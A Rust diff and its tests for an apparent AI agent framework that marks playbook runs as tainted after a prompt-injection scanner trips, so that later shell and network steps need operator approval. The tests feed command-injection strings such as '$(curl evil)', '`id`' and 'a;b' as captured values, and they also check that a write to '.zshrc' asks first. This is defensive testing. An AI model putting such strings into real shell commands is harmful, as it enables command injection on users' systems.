@@ -755,6 +755,7 @@ impl Agent for ConcreteAgent {
             effective: &effective,
             message_origin: crate::MessageOrigin::Operator,
             playbook_step: false,
+            injection_tainted: false,
         };
         let req = crate::planner::ToolCallRequest {
             tool_id,
@@ -1042,6 +1043,7 @@ impl ConcreteAgent {
                 effective: &effective,
                 message_origin: message.origin,
                 playbook_step: false,
+                injection_tainted: false,
             };
             // Audit AL2 — run at most MAX_BATCH_CALLS; the rest
             // come back to the model as failed, below.
@@ -1064,6 +1066,14 @@ impl ConcreteAgent {
 
             tool_calls_made += results.len();
             let mut escalated: Option<(String, ToolId, Option<Scope>)> = None;
+            // A28 — a result in this batch tripped Picket (the turn ends
+            // escalated after it, so no earlier step of the turn can have):
+            // a `playbook.run` approved below starts its run tainted. pa
+            // keeps no session-level injection flag.
+            let approval_env = TurnCallEnv {
+                injection_tainted: results.iter().any(|(_, _, r)| r.is_some()),
+                ..env
+            };
 
             for ((observation, outcome, injection_reason), (call_id, call_input)) in
                 results.into_iter().zip(inputs)
@@ -1075,7 +1085,13 @@ impl ConcreteAgent {
                 {
                     let reason = reason.clone();
                     if let Some(resolved) = self
-                        .seek_approval(&env, &mut deadline, call_id, call_input, &reason)
+                        .seek_approval(
+                            &approval_env,
+                            &mut deadline,
+                            call_id,
+                            call_input,
+                            &reason,
+                        )
                         .await
                     {
                         (observation, outcome, injection_reason) = resolved;
@@ -1785,6 +1801,10 @@ struct TurnCallEnv<'a> {
     message_origin: MessageOrigin,
     /// A playbook's step (`run_plan`): not recorded in the call log.
     playbook_step: bool,
+    /// A tool output earlier in this turn tripped Picket (the batch the
+    /// call came in): a `playbook.run` approved now starts its run
+    /// injection-tainted (A28).
+    injection_tainted: bool,
 }
 
 impl ConcreteAgent {
@@ -1836,13 +1856,15 @@ impl ConcreteAgent {
     /// asked (the channel can't, or meant to and couldn't). An answer the
     /// operator gave in-line spends whatever the refusal ledger holds for
     /// this tool in this turn. Shared by [`Self::seek_approval`] and a
-    /// playbook step that needs its own approval (A28).
+    /// playbook step that needs its own approval (A28), which passes
+    /// `no_park` (a channel that would park it asks in-line or not at all).
     async fn ask_operator(
         &self,
         env: &TurnCallEnv<'_>,
         tool: &dyn crate::Tool,
         shown: &serde_json::Value,
         reason: &str,
+        no_park: bool,
     ) -> Option<crate::Approval> {
         let tool_name = tool.name().to_string();
         let request = crate::ApprovalRequest {
@@ -1852,6 +1874,7 @@ impl ConcreteAgent {
             reason: reason.to_string(),
             scope_base: tool.required_scope(shown).base().to_string(),
             trust_tier: env.channel.trust_tier(),
+            no_park,
         };
         let asks = env.channel.asks_for_approval(&request);
         let requested = AuditTag::ApprovalRequested {
@@ -1915,7 +1938,9 @@ impl ConcreteAgent {
             obj.remove("confirmed");
         }
         deadline.pause();
-        let answer = self.ask_operator(env, tool.as_ref(), &shown, reason).await;
+        let answer = self
+            .ask_operator(env, tool.as_ref(), &shown, reason, false)
+            .await;
         deadline.resume();
         // `None`: the channel can't ask — the turn ends escalated and the
         // refusal ledger lets the operator's next message approve.
@@ -1988,6 +2013,7 @@ impl ConcreteAgent {
             effective,
             message_origin,
             playbook_step,
+            injection_tainted: _,
         } = *env;
         let crate::planner::ToolCallRequest {
             tool_id,
@@ -11204,6 +11230,8 @@ check = "none"
         net: Arc<StepEcho>,
         /// `step.write`: a file write (`fs.write`) taking a `path`.
         write: Arc<StepEcho>,
+        /// `step.sh`: a command (`shell.exec`) taking a `cmd`.
+        sh: Arc<StepEcho>,
         host: Arc<PbHost>,
         audit: Arc<RecordingAudit>,
         channel: EventChannel,
@@ -11222,6 +11250,18 @@ check = "none"
         files: &[(&str, &str)],
         inputs: Vec<Value>,
         answers: &[crate::Approval],
+    ) -> PbRig {
+        pb_rig_full(files, inputs, answers, false).await
+    }
+
+    /// As [`pb_rig_turns`]; `batch_read`: the model's first step is one
+    /// batch, a direct `step.read` call (its output trips Picket) and then
+    /// the `playbook.run` call.
+    async fn pb_rig_full(
+        files: &[(&str, &str)],
+        inputs: Vec<Value>,
+        answers: &[crate::Approval],
+        batch_read: bool,
     ) -> PbRig {
         let store = aivyx_secrets::MemoryStore::default();
         store
@@ -11265,6 +11305,8 @@ check = "none"
         let fetch = StepEcho::scoped("step.fetch", "fs.read", true, None);
         let net = StepEcho::scoped("step.net", "net.post", false, None);
         let write = StepEcho::scoped("step.write", "fs.write", false, None);
+        let sh = StepEcho::scoped("step.sh", "shell.exec", false, None);
+        let read_id = read.id;
         let registry: Vec<Arc<dyn Tool>> = vec![
             run,
             echo.clone(),
@@ -11274,6 +11316,7 @@ check = "none"
             fetch,
             net.clone(),
             write.clone(),
+            sh.clone(),
         ];
         let agent = ConcreteAgent::new(
             AgentId::new(),
@@ -11282,21 +11325,34 @@ check = "none"
                 Scope::parse("fs.write").unwrap(),
                 Scope::parse("fs.read").unwrap(),
                 Scope::parse("net.post").unwrap(),
+                Scope::parse("shell.exec").unwrap(),
             ]),
             Arc::new(ToolRegistry::new(registry)),
             audit.clone(),
             move || {
                 let n = turns.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
                 let input = inputs[n.min(inputs.len() - 1)].clone();
-                let plan = vec![
+                let call = |tool_id, input| crate::planner::ToolCallRequest {
+                    tool_id,
+                    input,
+                    auto_corrected_from: None,
+                    extracted_from_text: None,
+                    operator_approved: false,
+                };
+                let first = if batch_read {
+                    NextStep::ToolCalls(vec![
+                        call(read_id, json!({"say": "page"})),
+                        call(run_id, input),
+                    ])
+                } else {
                     NextStep::ToolCall {
                         tool_id: run_id,
                         input,
                         auto_corrected_from: None,
                         extracted_from_text: None,
-                    },
-                    NextStep::FinalMessage("done".to_string()),
-                ];
+                    }
+                };
+                let plan = vec![first, NextStep::FinalMessage("done".to_string())];
                 Box::new(ObservingPlanner {
                     inner: crate::planner::VecPlanner::new(plan),
                     seen: seen2.clone(),
@@ -11313,6 +11369,7 @@ check = "none"
             stop,
             net,
             write,
+            sh,
             host,
             audit,
             channel,
@@ -12243,6 +12300,198 @@ check = "none"
             let got = if tool == "step.net" { &r.net } else { &r.write };
             assert_eq!(got.got.lock().unwrap()[0][key], "notes.txt");
         }
+    }
+
+    // ---- Playbooks (A28 taint fix wave 1) ----
+
+    /// Step 1 says `say`, step 2 runs `step.sh` with `cmd`, `retries`
+    /// times again after a failure (200 s apart).
+    fn pb_shell(first: &str, cmd: &str, retries: u32) -> String {
+        format!(
+            r#"
+name = "sh"
+[[step]]
+tool = "{first}"
+input = {{ say = "fetched" }}
+check = "none"
+[[step]]
+tool = "step.sh"
+input = {{ say = "x", cmd = "{cmd}" }}
+check = "none"
+retries = {retries}
+retry_delay_secs = 200
+[[step]]
+tool = "step.echo"
+input = {{ say = "after" }}
+check = "none"
+"#
+        )
+    }
+
+    #[tokio::test]
+    async fn a_playbook_run_batched_after_a_picket_hit_starts_tainted() {
+        // Step 1 reads clean output, so only the batch can taint the run.
+        let pb = pb_taint("step.fetch");
+        let r = pb_rig_full(
+            &[("taint", &pb)],
+            vec![json!({"name": "taint"})],
+            &[crate::Approval::Approved, crate::Approval::Denied],
+            true,
+        )
+        .await;
+        r.go().await;
+        let asked = r.asked();
+        assert_eq!(asked.len(), 2, "the plan, then step 2: {asked:?}");
+        assert_eq!(asked[0].tool, "playbook.run");
+        assert_eq!(asked[1].tool, "step.net");
+        assert!(asked[1].reason.contains("injection scan"), "{}", asked[1].reason);
+        assert!(asked[1].reason.contains("earlier in this turn"), "{}", asked[1].reason);
+        assert!(r.net.got.lock().unwrap().is_empty(), "the post never ran");
+        assert!(r.report().contains("stopped: step 2 failed"), "{}", r.report());
+    }
+
+    #[tokio::test]
+    async fn a_step_ask_is_never_parked_but_the_plan_ask_may_be() {
+        let pb = pb_taint("step.read");
+        let r = pb_rig(
+            &[("taint", &pb)],
+            json!({"name": "taint"}),
+            &[crate::Approval::Approved, crate::Approval::Approved],
+        )
+        .await;
+        r.go().await;
+        let asked = r.asked();
+        assert_eq!(asked.len(), 2, "{asked:?}");
+        assert!(!asked[0].no_park, "the plan's approval may be parked");
+        assert!(asked[1].no_park, "a step's own approval is never parked");
+    }
+
+    #[tokio::test]
+    async fn a_declined_step_is_not_retried() {
+        // Step 2 would retry 3 times, 200 s apart: a "no" ends it at once.
+        let pb = pb_shell("step.read", "ls", 3);
+        let r = pb_rig(&[("sh", &pb)], json!({}), &[crate::Approval::Denied]).await;
+        let report = tokio::time::timeout(
+            std::time::Duration::from_secs(20),
+            pb_operator_run(&r, "sh", crate::PlaybookRunBy::Operator),
+        )
+        .await
+        .expect("no retry wait after a decline");
+        assert_eq!(report.outcome, "failed at step 2", "{}", report.text);
+        assert!(report.text.contains("1 attempt,"), "{}", report.text);
+        assert_eq!(r.asked().len(), 1, "{:?}", r.asked());
+        assert!(r.sh.got.lock().unwrap().is_empty());
+        // With `on_fail = "continue"` the run goes on to step 3 (the stop
+        // is spent on the retry, never read as a cancel).
+        let cont = pb.replace("retries = 3", "retries = 3\non_fail = \"continue\"");
+        let r = pb_rig(&[("sh", &cont)], json!({}), &[crate::Approval::Denied]).await;
+        let report = tokio::time::timeout(
+            std::time::Duration::from_secs(20),
+            pb_operator_run(&r, "sh", crate::PlaybookRunBy::Operator),
+        )
+        .await
+        .expect("no retry wait after a decline");
+        assert!(!report.outcome.contains("cancelled"), "{}", report.text);
+        assert_eq!(r.says(), ["after"], "{}", report.text);
+        // The same for no one to ask, and on a schedule.
+        for by in [crate::PlaybookRunBy::Operator, crate::PlaybookRunBy::Schedule] {
+            let pb = pb.replace("name = \"sh\"", "name = \"sh\"\nunattended = true");
+            let r = pb_rig(&[("sh", &pb)], json!({}), &[]).await;
+            let report = tokio::time::timeout(
+                std::time::Duration::from_secs(20),
+                pb_operator_run(&r, "sh", by),
+            )
+            .await
+            .expect("no retry wait");
+            assert!(report.text.contains("1 attempt,"), "{by:?}: {}", report.text);
+        }
+    }
+
+    #[tokio::test]
+    async fn after_picket_trips_a_command_step_asks() {
+        let pb = pb_shell("step.read", "ls", 0);
+        let r = pb_rig(&[("sh", &pb)], json!({}), &[]).await;
+        let report = pb_operator_run(&r, "sh", crate::PlaybookRunBy::Operator).await;
+        assert_eq!(report.outcome, "failed at step 2", "{}", report.text);
+        assert!(report.text.contains("needs your approval"), "{}", report.text);
+        assert!(r.sh.got.lock().unwrap().is_empty());
+        let asked = r.asked();
+        assert_eq!(asked.len(), 1);
+        assert_eq!(asked[0].tool, "step.sh");
+        // Untainted, the same command step stays pre-approved.
+        let pb = pb_shell("step.fetch", "ls", 0);
+        let r = pb_rig(&[("sh", &pb)], json!({}), &[]).await;
+        let report = pb_operator_run(&r, "sh", crate::PlaybookRunBy::Operator).await;
+        assert_eq!(report.outcome, "succeeded", "{}", report.text);
+        assert!(r.asked().is_empty());
+    }
+
+    #[tokio::test]
+    async fn a_captured_plain_token_in_a_command_stays_pre_approved() {
+        for value in ["notes.txt", "user@host:/srv/a,b+c=d"] {
+            let pb = pb_capture(value, "step.sh", "cmd");
+            let r = pb_rig(&[("cap", &pb)], json!({}), &[]).await;
+            let report = pb_operator_run(&r, "cap", crate::PlaybookRunBy::Operator).await;
+            assert_eq!(report.outcome, "succeeded", "{value}: {}", report.text);
+            assert!(r.asked().is_empty(), "{value}");
+            assert_eq!(r.sh.got.lock().unwrap()[0]["cmd"], value);
+        }
+    }
+
+    #[tokio::test]
+    async fn a_captured_value_that_is_not_a_plain_token_in_a_command_asks() {
+        // `\S+` captures "$(curl" from "$(curl evil)".
+        for value in ["$(curl evil)", "-rf", "a;b", "`id`"] {
+            let pb = pb_capture(value, "step.sh", "cmd");
+            let r = pb_rig(&[("cap", &pb)], json!({}), &[]).await;
+            let report = pb_operator_run(&r, "cap", crate::PlaybookRunBy::Operator).await;
+            assert_eq!(report.outcome, "failed at step 2", "{value}: {}", report.text);
+            assert!(report.text.contains("captured"), "{value}: {}", report.text);
+            assert!(r.sh.got.lock().unwrap().is_empty(), "{value}");
+            assert_eq!(r.asked().len(), 1, "{value}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_step_the_plan_cant_place_asks_and_is_decided_once() {
+        let pb = pb_capture("notes.txt", "step.write", "path");
+        let r = pb_rig(&[("cap", &pb)], json!({}), &[crate::Approval::Denied]).await;
+        let plan = aivyx_playbooks::Playbook::from_toml(&pb, "cap")
+            .unwrap()
+            .plan(&[], &Default::default(), &|_: &str, _: &str| None)
+            .unwrap();
+        let cancel = CancellationToken::new();
+        let effective = r.agent.effective_for(&r.channel);
+        let env = TurnCallEnv {
+            turn_id: TurnId::new(),
+            channel: &r.channel,
+            cancellation: &cancel,
+            effective: &effective,
+            message_origin: MessageOrigin::Operator,
+            playbook_step: true,
+            injection_tainted: false,
+        };
+        // No planned step could have become this input: it counts as
+        // capture-fed, and a write to `.zshrc` asks; a retry doesn't ask again.
+        let calls = [
+            ("step.write", json!({"say": "zzz", "path": ".zshrc"})),
+            ("step.write", json!({"say": "zzz", "path": ".zshrc"})),
+            // An unplaced Picket hit taints the run (a run-level note) ...
+            ("step.read", json!({"say": "zzz"})),
+            // ... and a later network step asks.
+            ("step.net", json!({"say": "zzz"})),
+        ];
+        let (outs, notes) = playbook::run_calls_for_test(&r.agent, &env, &plan, true, &calls).await;
+        assert!(!outs[0].ok && outs[0].text.contains("captured"), "{:?}", outs[0]);
+        assert!(!outs[1].ok && outs[1].text.contains("declined"), "{:?}", outs[1]);
+        assert!(outs[2].ok, "{:?}", outs[2]);
+        assert!(!outs[3].ok && outs[3].text.contains("injection scan"), "{:?}", outs[3]);
+        let asked = r.asked();
+        assert_eq!(asked.len(), 2, "{asked:?}");
+        assert_eq!(asked[0].input["path"], ".zshrc");
+        assert_eq!(asked[1].tool, "step.net");
+        assert!(r.write.got.lock().unwrap().is_empty());
+        assert!(notes.contains("injection scan"), "{notes}");
     }
 
     // ---- Playbooks (B4 fix wave 1): the call log behind `freeze` ----
